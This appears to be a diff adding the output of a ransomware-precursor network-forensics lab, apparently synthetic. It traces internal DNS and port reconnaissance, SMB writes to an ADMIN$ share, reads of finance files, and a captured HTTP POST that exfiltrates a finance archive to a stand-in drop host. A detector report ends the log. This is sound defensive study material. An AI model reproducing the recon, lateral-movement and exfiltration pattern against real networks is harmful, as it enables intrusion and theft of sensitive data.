@@ -1,0 +1,144 @@
+=== CMD 1: sha256sum & capinfos ===
+b1a65a1d39a6c645560d2149bf6f983763a3a59ed84fe5d41c886a10d83667c8  lesson43_ransomware_precursor.pcapng
+File name:           lesson43_ransomware_precursor.pcapng
+Number of packets:   111
+File size:           14 kB
+Capture duration:    81.518000 seconds
+Earliest packet time: 2026-12-21 09:00:00.500000
+Latest packet time:   2026-12-21 09:01:22.018000
+
+=== CMD 2: malformed check ===
+0
+
+=== CMD 3: IP conversations ===
+================================================================================
+IPv4 Conversations
+Filter:<No Filter>
+                                               |       <-      | |       ->      | |     Total     |    Relative    |   Duration   |
+                                               | Frames  Bytes | | Frames  Bytes | | Frames  Bytes |      Start     |              |
+10.40.10.22          <-> 10.40.20.12               14 1356 bytes      18 1624 bytes      32 2980 bytes    24.900000000        23.5420
+10.40.10.22          <-> 10.40.20.11               12 1092 bytes      16 1310 bytes      28 2402 bytes    24.100000000        11.6240
+10.40.10.22          <-> 10.40.1.10                 9 772 bytes      13 820 bytes      22 1592 bytes    11.500000000        56.0180
+10.40.10.22          <-> 198.51.100.77              4 442 bytes       7 2261 bytes      11 2703 bytes    70.000000000         0.6340
+10.40.10.14          <-> 192.0.2.50                 4 314 bytes       6 436 bytes      10 750 bytes     0.700000000         0.2200
+10.40.10.14          <-> 10.40.1.10                 2 242 bytes       2 165 bytes       4 407 bytes     0.000000000        81.5180
+10.40.10.22          <-> 10.40.20.15                1 54 bytes        1 54 bytes        2 108 bytes    22.500000000         0.0110
+10.40.10.22          <-> 10.40.20.18                1 54 bytes        1 54 bytes        2 108 bytes    23.300000000         0.0110
+================================================================================
+
+=== CMD 4: Internal DNS discovery ===
+1	Dec 21, 2026 09:00:00.500000000 UTC	10.40.10.14	updates.vendor-example.net
+13	Dec 21, 2026 09:00:12.000000000 UTC	10.40.10.22	dc01.corp.local
+15	Dec 21, 2026 09:00:13.400000000 UTC	10.40.10.22	fs01.corp.local
+17	Dec 21, 2026 09:00:14.800000000 UTC	10.40.10.22	fs02.corp.local
+19	Dec 21, 2026 09:00:16.100000000 UTC	10.40.10.22	bkup01.corp.local
+97	Dec 21, 2026 09:01:08.000000000 UTC	10.40.10.22	sync-cdn.drop-node.example
+110	Dec 21, 2026 09:01:22.000000000 UTC	10.40.10.14	intranet.corp.local
+
+=== CMD 5: AD & SMB 445 SYN sweep + RST/SYN-ACK responses ===
+21	Dec 21, 2026 09:00:18.500000000 UTC	10.40.10.22	10.40.1.10	389	··········S·
+22	Dec 21, 2026 09:00:18.512000000 UTC	10.40.1.10	10.40.10.22	52201	·······A··S·
+27	Dec 21, 2026 09:00:20.100000000 UTC	10.40.10.22	10.40.1.10	88	··········S·
+28	Dec 21, 2026 09:00:20.112000000 UTC	10.40.1.10	10.40.10.22	52202	·······A··S·
+33	Dec 21, 2026 09:00:23.000000000 UTC	10.40.10.22	10.40.20.15	445	··········S·
+34	Dec 21, 2026 09:00:23.011000000 UTC	10.40.20.15	10.40.10.22	52301	·······A·R··
+35	Dec 21, 2026 09:00:23.800000000 UTC	10.40.10.22	10.40.20.18	445	··········S·
+36	Dec 21, 2026 09:00:23.811000000 UTC	10.40.20.18	10.40.10.22	52302	·······A·R··
+37	Dec 21, 2026 09:00:24.600000000 UTC	10.40.10.22	10.40.20.11	445	··········S·
+38	Dec 21, 2026 09:00:24.612000000 UTC	10.40.20.11	10.40.10.22	52303	·······A··S·
+43	Dec 21, 2026 09:00:25.400000000 UTC	10.40.10.22	10.40.20.12	445	··········S·
+44	Dec 21, 2026 09:00:25.412000000 UTC	10.40.20.12	10.40.10.22	52304	·······A··S·
+49	Dec 21, 2026 09:00:34.000000000 UTC	10.40.10.22	10.40.20.11	445	··········S·
+50	Dec 21, 2026 09:00:34.012000000 UTC	10.40.20.11	10.40.10.22	53100	·······A··S·
+71	Dec 21, 2026 09:00:46.000000000 UTC	10.40.10.22	10.40.20.12	445	··········S·
+72	Dec 21, 2026 09:00:46.012000000 UTC	10.40.20.12	10.40.10.22	53101	·······A··S·
+
+=== CMD 6: SMB2 Lateral Movement & Share/File Access ===
+52	Dec 21, 2026 09:00:34.130000000 UTC	10.40.10.22	10.40.20.11	0		
+54	Dec 21, 2026 09:00:34.214000000 UTC	10.40.20.11	10.40.10.22	0		
+56	Dec 21, 2026 09:00:34.648000000 UTC	10.40.10.22	10.40.20.11	3	\\\\10.40.20.11\\ADMIN$	
+58	Dec 21, 2026 09:00:34.732000000 UTC	10.40.20.11	10.40.10.22	3		
+60	Dec 21, 2026 09:00:35.366000000 UTC	10.40.10.22	10.40.20.11	5	\\\\10.40.20.11\\ADMIN$	svc_stage.exe
+62	Dec 21, 2026 09:00:35.450000000 UTC	10.40.20.11	10.40.10.22	5	\\\\10.40.20.11\\ADMIN$	
+74	Dec 21, 2026 09:00:46.130000000 UTC	10.40.10.22	10.40.20.12	0		
+76	Dec 21, 2026 09:00:46.214000000 UTC	10.40.20.12	10.40.10.22	0		
+78	Dec 21, 2026 09:00:46.648000000 UTC	10.40.10.22	10.40.20.12	3	\\\\10.40.20.12\\Finance_Vault	
+80	Dec 21, 2026 09:00:46.732000000 UTC	10.40.20.12	10.40.10.22	3		
+82	Dec 21, 2026 09:00:47.366000000 UTC	10.40.10.22	10.40.20.12	5	\\\\10.40.20.12\\Finance_Vault	Q4_Board_Financials.xlsx
+84	Dec 21, 2026 09:00:47.450000000 UTC	10.40.20.12	10.40.10.22	5	\\\\10.40.20.12\\Finance_Vault	
+86	Dec 21, 2026 09:00:48.084000000 UTC	10.40.10.22	10.40.20.12	5	\\\\10.40.20.12\\Finance_Vault	Payroll_2026_Master.csv
+88	Dec 21, 2026 09:00:48.168000000 UTC	10.40.20.12	10.40.10.22	5	\\\\10.40.20.12\\Finance_Vault	
+
+=== CMD 7: Outbound HTTP Staging & Exfiltration ===
+6	Dec 21, 2026 09:00:01.230000000 UTC	10.40.10.14	192.0.2.50	80	GET	/status/check		
+8	Dec 21, 2026 09:00:01.314000000 UTC	192.0.2.50	10.40.10.14	51012		/status/check	200	14
+103	Dec 21, 2026 09:01:10.694000000 UTC	10.40.10.22	198.51.100.77	8080	POST	/sync/upload/finance_q4_archive.tar.gz		1637
+105	Dec 21, 2026 09:01:10.928000000 UTC	198.51.100.77	10.40.10.22	54200		/sync/upload/finance_q4_archive.tar.gz	200	135
+
+=== CMD 8: Follow TCP stream 9 (exfil headers + JSON response) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 9
+Node 0: 10.40.10.22:54200
+Node 1: 198.51.100.77:8080
+1380
+POST /sync/upload/finance_q4_archive.tar.gz HTTP/1.1
+Host: sync-cdn.drop-node.example:8080
+User-Agent: SyncAgent/1.9
+X-Host-ID: FIN-WKS-22
+X-Stage: pre-encrypt-exfil
+Content-Type: application/gzip
+Content-Length: 1637
+Connection: close
+
+......(k....]O[G..s...E/Z..v>.."..;.*.b;i#!YV.DH.D.....=K..~.7.iT..X...3.g.......W.O.....zs...y....r..?V..0.3.BL..aGd...d.}(..]o.7..)...............O..........e.uoz.zr4.O.........._.....b.n9......Mg..F..t4y3>.6............9..qy....;?.LG..'....h..|6>;...|1>...5.?.W:?.^..............7.._..'|.>....;.O.^..n6..n.......M7Y.-W.........g.A.xz.Y...........r}y..7.....tJ..t......l|4?...'....pn.U..mp.@./....V:.F}./[qM.T.
+-..........v..).+....V..Z.S.j|.V....z..U.....m.6...5.].P....i....k.K-.h.S..h..d*Zp.2R..N..
+.....S...dY..!v..?O.F.>.......V...ju..J.}&..h.{....v...y..O..v...v.....t....l.;.].....<.Hw...7..F.l.;....Tnc.lL.OL....=..vQ|..?....+...1#...'...cF<..r.2.cF<....l....-.l...D-.l...HT.t.Uh\.!+=mU..B.....V.q......U.>&...V...,.......L..........Q.5.J.9..L(...l2.D.3...JO..DT......J.9..0v..2.....3..l..d...$3..Gr%..!N..T...S,....>..(g..d\r..K.%g..d\r.1...r..Q.Is...".Q.8..q..g_2.9..J.5g.c.....)...q..q...}...3.R2.9..%.6g..V.....+..9..K.m....q.3..d....)..9.J%.6g\.d.....^a.3.Z2.r...'_.....[..[..[..#.....t..(..
+	226
+HTTP/1.1 200 OK
+Content-Type: application/json
+Content-Length: 135
+Connection: close
+
+{"status":"staged","archive":"finance_q4_archive.tar.gz","bytes":1637,"sha256":"b6458af00e180404","next_phase":"await_encrypt_signal"}
+
+===================================================================
+
+=== CMD 9: Carve HTTP objects, SHA-256 & tar contents ===
+total 20
+drwxr-xr-x 2 box box 4096 Dec 21 07:59 .
+drwxr-xr-x 3 box box 4096 Dec 21 07:59 ..
+-rw-r--r-- 1 box box   14 Dec 21 07:59 check
+-rw-r--r-- 1 box box  135 Dec 21 07:59 finance_q4_archive.tar(1).gz
+-rw-r--r-- 1 box box 1637 Dec 21 07:59 finance_q4_archive.tar.gz
+b6458af00e18040420abb05f6c3645bfc5b6e11a1f6374f20202896ec4861c0d  carved_exfil/finance_q4_archive.tar.gz
+-rw-r--r-- 0/0             148 2026-12-21 09:01 exfil_manifest.txt
+-rw-r--r-- 0/0            3648 2026-12-21 09:01 Q4_Board_Financials.csv
+-rw-r--r-- 0/0            2248 2026-12-21 09:01 Payroll_2026_Master.csv
+HOST=FIN-WKS-22 (10.40.10.22)
+SOURCE_SHARE=\\10.40.20.12\Finance_Vault
+STAGED_SERVICE=\\10.40.20.11\ADMIN$\svc_stage.exe
+PHASE=PRE_ENCRYPTION_EXFIL
+
+=== CMD 10: Automated Python Precursor Detector ===
+Ransomware Precursor Report written to cs3_ransomware_precursor_report.json
+Patient Zero : 10.40.10.22
+Total Events : 16
+Verdict      : CONTAIN_BEFORE_ENCRYPTION: Isolate 10.40.10.22, block 198.51.100.77, quarantine svc_stage.exe on 10.40.20.11
+  [Frame  13] Dec 21, 2026 09:00:12 UTC | 1_INTERNAL_RECON       | DNS lookup dc01.corp.local
+  [Frame  15] Dec 21, 2026 09:00:13 UTC | 1_INTERNAL_RECON       | DNS lookup fs01.corp.local
+  [Frame  17] Dec 21, 2026 09:00:14 UTC | 1_INTERNAL_RECON       | DNS lookup fs02.corp.local
+  [Frame  19] Dec 21, 2026 09:00:16 UTC | 1_INTERNAL_RECON       | DNS lookup bkup01.corp.local
+  [Frame  21] Dec 21, 2026 09:00:18 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.1.10:389
+  [Frame  27] Dec 21, 2026 09:00:20 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.1.10:88
+  [Frame  33] Dec 21, 2026 09:00:23 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.20.15:445
+  [Frame  35] Dec 21, 2026 09:00:23 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.20.18:445
+  [Frame  37] Dec 21, 2026 09:00:24 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.20.11:445
+  [Frame  43] Dec 21, 2026 09:00:25 UTC | 1_INTERNAL_RECON       | TCP SYN probe to 10.40.20.12:445
+  [Frame  56] Dec 21, 2026 09:00:34 UTC | 2_SMB_LATERAL_MOVEMENT | SMB2 TreeConnect \\10.40.20.11\ADMIN$
+  [Frame  60] Dec 21, 2026 09:00:35 UTC | 2_SMB_LATERAL_MOVEMENT | SMB2 Create/Open \\10.40.20.11\ADMIN$\svc_stage.exe
+  [Frame  78] Dec 21, 2026 09:00:46 UTC | 2_SMB_LATERAL_MOVEMENT | SMB2 TreeConnect \\10.40.20.12\Finance_Vault
+  [Frame  82] Dec 21, 2026 09:00:47 UTC | 2_SMB_LATERAL_MOVEMENT | SMB2 Create/Open \\10.40.20.12\Finance_Vault\Q4_Board_Financials.xlsx
+  [Frame  86] Dec 21, 2026 09:00:48 UTC | 2_SMB_LATERAL_MOVEMENT | SMB2 Create/Open \\10.40.20.12\Finance_Vault\Payroll_2026_Master.csv
+  [Frame 103] Dec 21, 2026 09:01:10 UTC | 3_STAGED_EXFILTRATION  | HTTP POST /sync/upload/finance_q4_archive.tar.gz (1637 bytes)
